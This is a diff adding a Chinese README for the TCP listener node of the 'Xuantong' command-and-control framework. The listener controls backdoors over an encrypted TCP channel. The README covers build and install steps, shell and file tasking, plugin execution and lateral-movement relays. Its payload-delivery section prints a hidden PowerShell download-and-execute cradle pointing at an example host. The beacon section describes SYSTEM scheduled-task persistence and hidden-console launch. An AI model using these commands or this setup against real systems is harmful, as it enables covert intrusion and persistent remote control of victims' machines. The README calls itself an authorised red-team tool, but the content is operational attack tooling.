@@ -1,0 +1,358 @@
+# TCP 监听器节点（`tcp-listener`，`spec=tcp/v1`）
+
+生产取向的 TCP 协议监听器节点：`kind=listener` + `spec=tcp/v1`，数据面走 XTLP/1
+（`xuantong/tcpproto`）。master 通过 gRPC 管理主机与任务，被控端（后门）通过 TCP
+数据面回连；master 不关心 TCP 侧的帧、握手与加密。
+
+```
+master ──gRPC 7970（单令牌鉴权）──▶ 本节点 ──TCP 27901（XTLP/1，AES-256-GCM）──▶ 后门
+```
+
+- 当前版本：**1.7.1**（见 [`VERSION`](VERSION) / [`CHANGELOG.md`](CHANGELOG.md)）
+- 安装包：`xt-package/1` 标准包，发布在 [`listener_tcp` release](https://github.com/pkcn445/xuantong_worker/releases)；安装说明见 [`packaging/README-package.md`](packaging/README-package.md)
+
+## 0. 与 SDK 的关系（重要）
+
+本实现只用 SDK 的接口与底座，**SDK 源码不随本仓库提交**（避免把 SDK 源码、依赖与
+vendor 混进节点实现）：
+
+- `go.mod` 通过 `replace xuantong/sdk => ../../sdk`、`replace xuantong/tcpproto => ../../sdk/tcpproto`
+  引用 SDK；
+- 构建前把 SDK 放到**仓库根**的 `sdk/` 目录（仓库根 `.gitignore` 已忽略 `/sdk/`）：
+
+  ```bash
+  # 方式一：平台交付包里的 SDK.zip 解压到 xuantong_worker/sdk
+  # 方式二：从主仓复制（SDK 与主仓同源）
+  git clone https://github.com/pkcn445/xuantong /tmp/xuantong
+  cp -a /tmp/xuantong/sdk <仓库根>/sdk
+  ```
+
+- 目录结构：
+
+  ```
+  listener/tcp-listener/
+    README.md              # 本文件（协议、构建、能力、配置、限制）
+    VERSION CHANGELOG.md   # 节点版本与变更记录
+    main.go  service.go …  # 节点实现（package main）
+    *_test.go              # 单元 / 协议 / 集成测试
+    go.mod  go.sum         # 独立 Go module（xuantong/tcplistener）
+    config.example.json    # 节点配置（config.json）无密钥模板
+    tcp.example.json       # 数据面配置（tcp.json）字段示例
+    packaging/             # xt-package/1 打包与安装
+      package.sh  install.sh  install-systemd.sh
+      config.template.json  xt-listener.service  README-package.md
+  ```
+
+## 1. 构建
+
+要求 Go 1.27（[`go.mod`](go.mod) 声明 `go 1.27`）。
+
+```bash
+# 前置：SDK 已放到 <仓库根>/sdk（见上一节）
+cd listener/tcp-listener
+
+# 当前平台构建（本地调试用）
+go build -trimpath -ldflags "-s -w" -o dist/xt-listener .
+
+# Linux/amd64 节点二进制（部署用）
+CGO_ENABLED=0 GOOS=linux GOARCH=amd64 \
+  go build -trimpath -ldflags "-s -w" -o dist/xt-listener .
+
+# 自检
+gofmt -l .
+go vet ./...
+go test ./...
+```
+
+> 单元测试里的**编译集成用例**需要真实的后门源码树：缺省找 `../beacon-tcp`，
+> 找不到时自动跳过；也可用 `XT_BEACON_SRC=<beacon-tcp 源码目录> go test ./...`
+> 跑全量（建议指向 `<仓库根>/sdk/examples/beacon-tcp`）。
+
+## 2. 打包与安装
+
+```bash
+# 打 xt-package/1 标准安装包（linux/amd64）→ dist/
+cd listener/tcp-listener
+bash packaging/package.sh
+# 产物：
+#   dist/listener_tcp-v1.7.1-linux-amd64.tar.gz
+#   dist/SHA256SUMS.txt
+
+# 目标机上：
+tar -xzf listener_tcp-v1.7.1-linux-amd64.tar.gz
+cd tcp-listener
+sudo XT_RPC_LISTEN=0.0.0.0:7970 XT_LISTEN_DATA=0.0.0.0:27901 sh ./install.sh
+```
+
+安装脚本负责 `--init` 引导、配置落盘、systemd 服务化、就绪判定与 `xt-deploy/1`
+部署结果（末行 JSON 含 16 位接入密钥）。完整参数、配置字段、升级/回滚/排障见
+[`packaging/README-package.md`](packaging/README-package.md)。
+
+手工部署（不走安装包）：
+
+```bash
+# 1) 初始化（幂等）：写配置、key.txt、tcp.json；--init 不绑定端口
+./xt-listener --init --config /opt/xuantong/tcp-listener/config.json \
+  --set name=tcp-listener \
+  --set rpc_listen=0.0.0.0:7970 \
+  --set listen=0.0.0.0:27901 \
+  --set public_addr=<节点对后门可达的地址>:27901
+
+# 2) 起服务（单元模板见 packaging/xt-listener.service）
+install -m 0644 packaging/xt-listener.service /etc/systemd/system/xt-listener.service
+systemctl daemon-reload && systemctl enable --now xt-listener
+
+# 3) 查看接入密钥（启动横幅里也会打印一次）
+cat /opt/xuantong/tcp-listener/key.txt
+```
+
+> `--set listen=` 决定**数据面**端口：首次初始化时 SDK 配置还不存在，必须在这时给；
+> 之后 `tcp.json` 的 `listen` 优先级更高。`--init` / `--regen-key` 只写配置就退出，
+> `--set` 只能与 `--init` 一起用。
+
+## 3. 两个配置文件
+
+| 文件 | 归谁 | 内容 | 权限 |
+|---|---|---|---|
+| `config.json`（手工部署时缺省名 `listener_sdk.json`） | SDK（`--init` 生成） | `name` / `rpc_listen` / `rpc_addr` / `public_addr` / `listen` / `keys.access_key` | 0600 |
+| `key.txt` | SDK（唯一事实来源） | 16 位接入密钥（master 添加节点时填它） | 0600 |
+| `tcp.json` | 本节点 | `listen`（数据面监听）、`psk`（与后门共享的唯一长期秘密）、可选 `allow_from` / `max_sessions`、`lateral`（横向链路段，见 §6） | 0600 |
+
+优先级：`tcp.json.listen` > `config.json.listen` > `0.0.0.0:27901`。
+首次启动时若 `tcp.json` 不存在会自动生成（随机 32 字节 PSK，写 hex）。
+
+> PSK 绝不进 `meta_json` / `capability_json` / 日志 / 任务摘要 / 错误信息。
+> `lateral.node_secret` 与 `lateral.route` 同样只在 `tcp.json` 里，节点不会在
+> 主动生成以外的地方再落一份。
+
+字段示例：[`config.example.json`](config.example.json)、[`tcp.example.json`](tcp.example.json)。
+
+## 4. master 侧
+
+前端「节点管理 → 添加」：IP = 节点可达 IP，端口 = `rpc_listen` 的端口，密钥 = `key.txt` 内容。
+添加后点「探活」，台账里应看到：
+
+- `kind=listener`、`spec=tcp/v1`、`features=["console_v1","host_command_v1"]`；
+- 能力清单 20 个操作（见 §5）；
+- `meta_json.extra` 里 `transport=tcp` / `proto=xtlp/1` / `port=<数据面端口>`。
+
+启用横向链路后（`tcp.json` 的 `lateral.enabled=true`）另外多出：
+
+- `features=["console_v1","host_command_v1","lateral_v1","builder_v1"]`；
+- 能力清单 27 个操作（新增 `host.lateral.list/create/start/close/remove` 与
+  `implant.menu` / `implant.generate`）；
+- `meta_json.extra.lateral.protocol=xt-lateral/v1`、`relay=<中继端口>`、`route=<随机路由>`。
+
+## 5. 已实现 / 未实现
+
+| 能力 | 状态 | 说明 |
+|---|---|---|
+| 9 个必需方法 | ✅ | 列表/详情/下发/结果/清空/目录/备注/移除/回连地址 |
+| `ListHostsPaged` | ✅ | 节点侧关键字、状态过滤与统计（`all/online/offline` 为关键字过滤后口径） |
+| `ConsoleExec` | ✅ | `hosts` / `sessions` / `stats` / `kick <host>` / `payload`（见 §7）；`help` 由 SDK 渲染 |
+| payload 下载服务（控制台命令） | ✅ | CS Scripted Web Delivery 风格：`payload <端口>` 开放下载端口并返回 PowerShell 上线指令，范围只在节点自身（不新增 RPC / 不改 master / 不进能力清单） |
+| `HostExec` | ✅ | 固定 `shell`（0xA1）、`execute`（0xB2）；扩展 `sleep`（0x002）、`dir`（0xA4）、`proc`（0xA2）、`plugin list` / `plugin kill <编号>`（0xAB）、`peers`（本地输出） |
+| `plugin.load` | ✅（含后门执行） | 监听器对 0xA8 完全透明、凭据段脱敏；配套后门负责取件与 bof/pe/elf/exe 执行 |
+| 文件投递 / 回传（0xA5 / 0xA6） | ✅（含后门执行） | 节点只做不透明中转；后门走拉取落地 / 推送回传（需 file 节点路由配置） |
+| 横向链路（4 个可选方法） | ✅（按配置开关） | `tcp.json` 的 `lateral.enabled=true` 时启用；未启用时回 `UNIMPLEMENTED`、不声明能力（fail-closed）。见 §6 |
+| Builder / 载荷生成 | ✅（按配置开关） | 与横向链路同一个开关；需要 Go 工具链与 beacon 源码树，缺任一项时菜单返回 `available=false` + 可读原因 |
+| 插件治理（0xAB） | ✅（含后门执行） | 后门维护运行中插件登记表并响应 `list` / `kill\|<编号>`；后门声明 `plugin_ctl_v1` 后节点才放行 |
+| 超级终端（0xB3 / `dp_key_v1`） | ✅（含后门执行） | 监听器对 0xB3 只是不透明中转；后门声明 `dp_key_v1` 并直连 pty 节点的终端 WebSocket（字节流不经本节点/master） |
+| 注入 / 克隆 / 终止进程 / 端口转发 / 文件删除 / 压缩 / 改名 / 建目录 | ❌ | 通道不提供，能力清单**不声明**（fail-closed） |
+
+## 6. payload 下载服务（控制台命令，CS Scripted Web Delivery 风格）
+
+节点控制台执行 `payload <端口>` 后，本节点在本地开放 HTTP 下载端口，并返回与
+Cobalt Strike「Scripted Web Delivery」同形的 PowerShell 上线指令。支持多个端口
+并存，`payload list` 列出当前已开启的全部链接。功能范围只在节点自身：不新增 RPC、
+不改 master、不占能力清单，入口就是既有的 `worker.console.exec`。
+
+```text
+> payload 18080
+[+] payload 下载端口已开放：http://203.0.113.10:18080（监听 0.0.0.0:18080）
+[+] 载荷：xt-beacon-windows-amd64.exe（3.30 MB，sha256=…）
+[+] 路由：/a（上线脚本）→ /3f2a9c…c1.exe（载荷）
+[+] 来源限制：无（任意可达主机均可下载；用完执行 payload stop <端口> 关闭）
+
+PowerShell 上线指令（CS 风格，复制到目标执行）：
+powershell -nop -w hidden -c "IEX ((new-object net.webclient).downloadstring('http://203.0.113.10:18080/a'))"
+```
+
+- 端口缺省监听 `0.0.0.0`，`--bind <IP>` 可改；对外地址缺省取 `config.json` 的
+  `public_addr` 主机部分，可用 `--host <IP/域名>` 覆盖；
+- `--path </a>` 改上线脚本路由（缺省与 CS 一致的 `/a`）；载荷路由每次启动随机生成；
+- `--allow <IP或CIDR,...>` 限制可下载来源（缺省不限制），名单外来源返回 403；
+- **多个端口可以并存**；同一端口重复执行且参数一致时幂等复用，参数变化才替换该端口；
+- `payload list` 列出全部 HTTP 链接；`payload status` 列出全部服务详情；
+  `payload stop [端口]` 关闭指定端口（不带端口即全部关闭）；`payload rebuild`
+  重新编译载荷并热替换到所有端口；端口**不持久化**，节点重启即消失；
+- 载荷由本节点编译，复用 `tcp.json` 的 `lateral.builder` 配置（`beacon_src` /
+  `go_bin` / `target_go_bin` / `work_dir`）；配置了 `target_go_bin` 时按 Windows 7
+  兼容工具链（go 1.20）编译；产物内嵌数据面回连地址与 PSK，**只驻留内存、不落盘**；
+- 上线脚本单行、兼容 PowerShell 2.0/Win7：下载到 `%TEMP%` 后用 `cmd /c start /b`
+  拉起（隐藏控制台，非交互会话关闭后仍存活）；
+- 安全：命令输出与日志都不含 PSK；只有「上线脚本」「载荷」两条内存路由，未知路由
+  404；请求日志只记来源 IP / 方法 / 路由。
+
+## 7. 横向链路（`xt-lateral/v1`）
+
+节点实现 `listenerworker.LateralProvider` 的四个可选方法，并终止 `xt-lateral/v1`
+链路：叶子后门的控制面（XTLP/1）跑在链路流上，主机台账、任务队列、结果回写与直连
+主机完全一致。
+
+```
+父级后门 ──0xB6 字节泵──▶ 中继端点（独立 TCP 端口）──▶ xt-lateral/v1 ──▶ 叶子后门
+   │                        （节点终止 AEAD，stream 还原成连接）              │
+   └──────────────────────── 叶子控制面（XTLP/1）跑在 stream 0 ────────────┘
+```
+
+配置（`tcp.json` 的 `lateral` 段）：
+
+```json
+{
+  "lateral": {
+    "enabled": true,
+    "listen": "0.0.0.0:27902",
+    "public_host": "203.0.113.10",
+    "route": "<首启生成的 32 位随机路由>",
+    "node_secret": "<首启生成的 32 字节秘密>",
+    "max_links": 64,
+    "max_depth": 4,
+    "max_streams": 32,
+    "pending_ttl_seconds": 3600,
+    "offline_ttl_seconds": 86400,
+    "builder": {
+      "go_bin": "/usr/local/go/bin/go",
+      "beacon_src": "/opt/xuantong/beacon-src/examples/beacon-tcp",
+      "work_dir": "/opt/xuantong/build",
+      "target_go_bin": "/opt/xuantong/go1.20/bin/go"
+    }
+  }
+}
+```
+
+- `route` 与 `node_secret` **首启自动生成并落盘**，重启复用：路由变了父级手里的中继
+  地址就失效，`node_secret` 变了所有未撤销的链路都失效（`link_key` / `relay_key`
+  都由它派生）；
+- `public_host` 是中继端点对外可达的地址；缺省取 `config.json` 的 `public_addr` 的主机部分；
+- `builder.beacon_src` 指向 beacon 源码树（编译叶子载荷用）；`builder.target_go_bin`
+  是 Windows 7 目标的 go 1.20 工具链（Go 1.21 起不支持 Win7）；
+- 启用后需要重启节点（配置在启动期读）。
+
+操作流程：master「创建链路」→ 节点编译叶子载荷（内嵌 `link_id` / `link_key`）→
+「启动链路」→ 父级后门执行 0xB6 连中继端点并拨叶子 → 叶子在链路上完成握手上线
+（台账里 `entry=lateral`、`depth=n`）→ 「关闭链路」撤链路。
+
+### 与规范的形态偏差（务必知悉）
+
+规范 `sdk/spec/lateral-movement.md` §8.1 要求中继端点挂在控制面同一 HTTP(S) 服务上
+（随机路径的 WebSocket）。**本节点是 XTLP/1 over TCP，没有 HTTP 服务面**，因此中继
+端点是**独立 TCP 端口**：
+
+| | 规范 | 本节点 |
+|---|---|---|
+| 端点 | HTTP 上的随机路径 WebSocket | 独立 TCP 端口（`lateral.listen`） |
+| 凭据 | HTTP 头 `X-XT-Relay-Key` / `X-XT-Edge-Id` | 握手行第 5/6 段（route / relay_key） |
+| 0xB6 第 3 段 | `ws://…` | `tcp://<host>:<port>/<route>` |
+| 错误码 | WebSocket 关闭码 4001-4006 | 同一套数值，改为错误行 `error|<code>|<reason>` |
+
+其余语义（随机路由、per-link 凭据、常数时间比较、伪装响应、状态机、密钥派生、主机
+归属计算）与规范一致。
+
+## 8. 主机信息字段口径（与平台内置实现对齐）
+
+master 控制台的「主机详情」与「主机列表」直接展示这些字段，口径以**平台内置实现**
+为准：
+
+| 字段（proto） | 口径 | 实现位置 |
+|---|---|---|
+| `local_ip` | 后门自报的**本机出口 IP**（后门按平台 `GetLocalIp()` 口径探测，失败报「未知」） | 配套后门 `config.go` |
+| `remote_ip` | **出口 IP**，由节点按连接口径确定，不采信后门自报：直连 = 节点看到的对端 IP；横向叶子 = 链路父级主机的出口 IP（逐级继承） | `ingress.go: remoteIPOf()`、`lateralrelay.go: lateralParentIP()` |
+| `code_type` | **编译语言**，恒为 `"Golang"`（架构在 `cpu` 字段） | 配套后门 |
+| `alive_time` | **最近一次心跳**的 Unix 秒：每次 POLL / PING / 结果回写都刷新；离线后保留最后一次心跳 | `ledger.go: touch()` |
+| `sleep_time` | 后门如实自报的心跳间隔；0x002 改间隔后随下一次 POLL（以及当次 RESULT）刷新 | `ledger.go: touch()` + `ingress.go` RESULT 分支 |
+| `caps` | 后门如实声明，原样透传（master 据此 fail-closed 门控任务类型） | `ledger.go: applyHostInfo` |
+
+> 平台前端的主机**列表页表格本身没有独立的 IP 列**——IP 只在**主机详情页**显示
+> 两行「主机本地 IP」/「出口 IP」；列表页主单元格副标题优先显示 `entry_addr`，
+> 其次 `local_ip`。因此本节点保证这两个字段取值正确。
+
+## 9. 错误语义
+
+- 业务失败（主机不存在、主机离线、队列满、参数非法）→ `ok=false` + 可读 `message`，gRPC error 为 nil；
+- 未实现的可选方法 → `codes.Unimplemented`；
+- 错误密钥 → `UNAUTHENTICATED`；
+- **从不**用 `Unavailable` / `Internal` / `Unknown` 表达业务失败（会被 master 记为节点离线）。
+
+## 10. 已知限制
+
+1. **队列上限 50 条/主机**：满了回 `ok=false`（不静默丢弃）。未回结果的任务在**重连后
+   重新派发**（至少一次语义）——断链时结果没回来的任务会再执行一次。
+2. **离线主机不接任务**：无活动会话时 `SendCommand` 直接业务失败，避免任务永远停在「排队中」。
+3. **目录内容格式按 master 契约**：`GetFileDir.content` 是 `[[目录项...],[文件项...]]`，
+   每项 `名称*大小*权限`；**大小是人类可读串**（`0 B` / `2.72 KB`），与内置实现逐项一致。
+4. **中文输出编码**：后门送上来的是 GBK（中文 Windows）时，节点侧转 UTF-8（GB18030 解码）；
+   文件名在 JSON 里无法承载的非法 UTF-8 由后门 `b64:` 转义、节点侧还原。进程快照同样
+   先归一再进 proto（非法 UTF-8 会让整个 `ListHosts` 序列化失败）。
+5. **`ModConfig` 只回写 `config.json` 的 `public_addr`**：`GetStatus.meta_json` 由 SDK 在
+   启动时组装，master 看到新值需重启节点或重新探活。
+6. **单进程内存台账**：重启后主机记录与任务日志清空（后门会自动重连并重新上线）。
+7. **配套后门必须在 Win7 上用 Go ≤ 1.20 编译**：Go 1.21 起不再支持 Windows 7，用新版
+   工具链编出来的二进制在 Win7 上**启动即挂**（无任何输出）。`go.mod` 里的 `go 1.20`
+   只约束语言与标准库版本，**不约束运行时**——必须真的用 1.20 的工具链交叉编译。
+8. **payload 下载服务是明文 HTTP、无鉴权**：只应在需要投放时短开短关（`payload stop`），
+   并尽量配合 `--allow` 来源白名单；载荷路由随机但不应被当作访问控制。
+9. **横向链路台账只在内存里**：节点重启后链路记录清空，由 master 重新创建链路并下发
+   0xB6 恢复；只支持 TCP 传输与 `bind` / `reverse` 两个方向；数据面代拨（OPEN(connect)）
+   未开放。
+10. **载荷编译需要目标机具备工具链与源码树**：本安装包默认不带 SDK 源码与 Go 工具链，
+    需要在 `tcp.json` 的 `lateral.builder` 里指向现场准备好的路径（见安装说明 §8）。
+
+## 11. 配套后门
+
+后门（`beacon-tcp`）**不随本仓库提交**，它是 SDK 示例的一部分，需要从 SDK 获取
+（与上文的 SDK 放置方式一致）：
+
+| 步骤 | 命令 |
+|---|---|
+| 编译（Win7） | `GOROOT=/path/to/go1.20 GOOS=windows GOARCH=amd64 CGO_ENABLED=0 /path/to/go1.20/bin/go build -trimpath -ldflags "-s -w" -o beacon.exe .` |
+| 生成配置 | `beacon.exe -init -listener <节点>:27901 -psk <tcp.json 的 psk>` |
+| 常驻（Win7） | 计划任务 `XTBeacon`，`onstart`，`SYSTEM` |
+| 编译（Linux） | `CGO_ENABLED=0 GOOS=linux go build -o beacon .` |
+
+后门的 `beacon_id` 由 `hostname|machineID` 派生，与运行账户无关——以 SYSTEM 计划任务
+运行与交互式登录会得到同一个标识。
+
+后门靠 `beacon.json` 的 `lateral.role` 决定横向角色（`parent` / `leaf`，不配就是直连后门）；
+叶子载荷通常不用手写配置：节点编译时把 `link_id` / `link_key` / 传输与方向注进二进制。
+
+## 12. 自检
+
+```bash
+# 单元 / 协议 / 集成测试
+go vet ./... && go test ./...
+
+# 合同自检（黑盒，需要 SDK 里的 workercheck）
+cd <SDK 目录>
+go run ./cmd/workercheck -addr 127.0.0.1:7970 -key "$(cat key.txt)" -kind listener
+# 期望：至少 L2；本节点为 L3（方法集与声明的可选能力全部 PASS）
+
+# 安装包自检（不需要 root，只渲染配置与单元）
+cd listener/tcp-listener
+bash packaging/package.sh
+sh packaging/install.sh --render-only /tmp/tcp-render
+```
+
+## 13. 版本与变更
+
+- 节点版本见 [`VERSION`](VERSION)，对外变更见 [`CHANGELOG.md`](CHANGELOG.md)；
+- RPC 契约版本见 SDK 的 `xt-worker-contract/v1`（未变）；本节点自声明的协议标识是
+  `tcp/v1`，线协议版本见 `tcpproto`；
+- 本仓库收录时配套改动（不改变节点对外版本）：SDK 不再随仓库提交、打包/安装脚本
+  按 `xt-package/1` 重写、载荷编译的相对路径问题修复、编译集成用例支持 `XT_BEACON_SRC`。
+
+## 许可证与免责声明
+
+本仓库代码默认以 [MIT](../../LICENSE) 许可证授权。玄同是授权红队 / 渗透测试工具，
+只能用于取得明确书面授权的资产与隔离实验环境；使用者需自行确认授权范围并遵守当地
+法律法规，作者不对任何未授权使用或由此造成的损失负责。
